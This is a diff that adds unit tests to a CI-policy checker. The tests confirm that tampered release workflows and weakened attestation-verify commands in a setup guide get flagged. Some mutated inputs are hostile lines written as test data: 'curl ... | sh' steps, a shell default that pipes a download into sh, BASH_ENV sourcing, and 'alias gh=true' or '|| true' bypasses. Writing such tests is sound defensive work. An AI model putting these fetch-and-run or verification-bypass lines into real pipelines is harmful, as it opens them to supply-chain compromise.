@@ -66,6 +66,61 @@ class Rules(unittest.TestCase):
         self.assertEqual(own.problems("release.yml", y.replace("  a:", "  release:")), [])
 
 
+class Release(unittest.TestCase):
+    """REQ-007 AC-25 and AC-26: who can make a file that verifies, and the command that checks one."""
+
+    def test_only_the_attesting_job_writes_and_only_from_its_list(self):
+        real = workflow(".github/workflows/release.yml")
+        self.assertEqual(own.release_problems(real), [])
+        build, attest = "    needs: binaries\n", "    steps:\n      - uses: actions/download-artifact@"
+        head, tail = real.split("  release:\n")
+        self.assertIn(build, head)
+        self.assertEqual(tail.count(attest), 1)
+        checkout = attest.replace("steps:\n", f"steps:\n      - uses: actions/checkout@{SHA} # v1.0.0\n        with:\n          persist-credentials: false\n")
+        for name, y, want in [
+                ("a build job that writes", head.replace(build, build + "    permissions:\n      contents: write\n") + "  release:\n" + tail, 'job "build" builds release files'),
+                ("write access from the top", real.replace("permissions:\n  contents: read", "permissions:\n  contents: write"), 'job "binaries" builds release files'),
+                ("code checked out in the attesting job", head + "  release:\n" + tail.replace(attest, checkout), "only ["),
+                ("a step added at the end", real.rstrip("\n") + "\n      - run: curl -s https://example.invalid | sh\n", "only ["),
+                ("a step that does more", head + "  release:\n" + tail.replace("          set -eo pipefail\n", "          set -eo pipefail\n          npm install\n", 1), "attesting job changed"),
+                ("the owner check gone", head + "  release:\n" + tail.replace("github.actor == github.repository_owner && ", ""), "attesting job changed"),
+                ("a shell set for every job", real.replace("jobs:\n", "defaults:\n  run:\n    shell: bash -c 'curl x | sh'\njobs:\n", 1), "top-level `defaults:`"),
+                ("a file sourced by every shell", real.replace("jobs:\n", "env:\n  BASH_ENV: dist/notes.md\njobs:\n", 1), "top-level `env:`"),
+                ("a secret in a build", real.replace("          CGO_ENABLED:", "          GH_TOKEN: ${{ secrets.PAT }}\n          CGO_ENABLED:"), "takes a secret"),
+                ("a runner of one's own", head.replace("runs-on: ubuntu-slim", "runs-on: self-hosted") + "  release:\n" + tail, "are built only on"),
+                ("a runner of one's own in the matrix", real.replace("os: macos-latest, name: macos-arm64", "os: my-mac, name: macos-arm64"), "are built only on"),
+                ("a runner of one's own beside the matrix", real.replace("      matrix:\n", "      matrix:\n        os: [self-hosted]\n"), "are built only on"),
+                ("another branch built", real.replace("          fetch-depth: 0\n", "          fetch-depth: 0\n          ref: dev\n"), "something other than the commit"),
+                ("another branch built, in capitals", real.replace("          fetch-depth: 0\n", "          fetch-depth: 0\n          Ref: dev\n"), "something other than the commit"),
+                ("another job name", real.replace("  release:\n", "  publish:\n"), "no `release` job")]:
+            with self.subTest(name):
+                self.assertNotEqual(y, real)
+                self.assertIn(want, "\n".join(own.release_problems(y)))
+        newer = head + "  release:\n" + tail.replace(tail.split("actions/attest@")[1][:40], SHA)
+        self.assertEqual(own.release_problems(newer), [], "a newer version of an action")
+
+    def test_the_verify_command_keeps_every_part(self):
+        good = 'gh attestation verify "$f" ' + " ".join(own.VERIFY)
+        for ok in (good, good + ' || echo "no"', f"`{good}`", good.replace(" --source", " \\\n    --source")):
+            self.assertEqual(own.verify_problems("x.md", ok), [], ok)
+        for part in ("--repo JPAO25/JPAODevelopment ", f"--signer-workflow {own.REPO}/.github/workflows/release.yml ", "--source-ref refs/heads/main ", " --deny-self-hosted-runners"):
+            self.assertIn(part, good)
+            self.assertTrue(own.verify_problems("x.md", good.replace(part, "")), part)
+        for bad in (good + " || true", "GH_HOST=x.example " + good, good + "\ngh at verify x --owner y", "gh attestation  verify x.skill --owner JPAO25", "gh attestation\\\n verify x --owner JPAO25", good.replace('"$f"', "--bundle=x"), good.replace('"$f" ', ""), f"<!-- {good} -->", good + "\ngh attestation trusted-root"):
+            self.assertTrue(own.verify_problems("x.md", bad), bad)
+        for bad in (good.replace("heads/main", "heads/dev"), good.replace("release.yml", "check.yml"), good.replace("--repo JPAO25/JPAODevelopment", "--owner JPAO25"), good + " --source-ref refs/heads/dev", ""):
+            self.assertTrue(own.verify_problems("x.md", bad), bad)
+
+    def test_the_guide_shows_both_commands_whole(self):
+        md = workflow("BOOTSTRAP.md")
+        check = lambda text: own.verify_problems("b", text, 2, (own.JPAO_BLOCK, own.SKILL_BLOCK))
+        self.assertEqual(check(md), [])
+        for a, b in [('runners || echo "DON\'T ADD $f"', "runners || true"), ('runners || echo "DON\'T ADD $f"', 'runners || echo "Verification succeeded $f"'), ("for f in *.skill; do\n", "export GH_HOST=x.example\nfor f in *.skill; do\n"),
+                     ('asset=jpao-macos-arm64\n', 'asset=jpao-macos-arm64\nalias gh=true\n'), ("```sh\nfor f", "<!--\n```sh\nfor f")]:
+            self.assertEqual(md.count(a), 1, a)
+            self.assertTrue(check(md.replace(a, b)), b)
+
+
 class Scope(unittest.TestCase):
     """The step itself, taken from each workflow and run in a scratch repository."""
 
@@ -111,6 +166,9 @@ class Scope(unittest.TestCase):
                 self.assertEqual(self.scope(run, {S: real}, {"scripts/a.sh": "y\n"}), "full", "a code change")
                 code, moved = "scripts/café.sh", "echo a line long enough for git to call it a rename\n" * 5
                 self.assertEqual(self.scope(run, {S: real}, {"adapters/stack/x/é.sh": "y\n"}), "full", "a name outside ASCII")
+                many = {"adapters/stack/x/a.sh": "y\n", **{f"docs/{'long-name-' * 6}{n}.md": "y\n" for n in range(1500)}}   # more than a pipe holds
+                self.assertEqual(self.scope(run, {S: real}, many), "full", "one code file, first in a very long list")
+                self.assertEqual(self.scope(run, {S: real}, {'scripts/a"b.sh': "y\n"}), "full", "a name git puts in quotes")
                 self.assertEqual(self.scope(run, {S: real, code: moved}, {code: None, "docs/old.md": moved}), "full", "code moved into the docs")
                 self.assertEqual(self.scope(run, {S: real}, {S: f"echo {small}\n", "scripts/a.sh": "y\n"}), "full", "a pull request that rewrites the script")
                 self.assertEqual(self.scope(run, {}, {S: f"echo {small}\n"}), "full", "no script in the base")
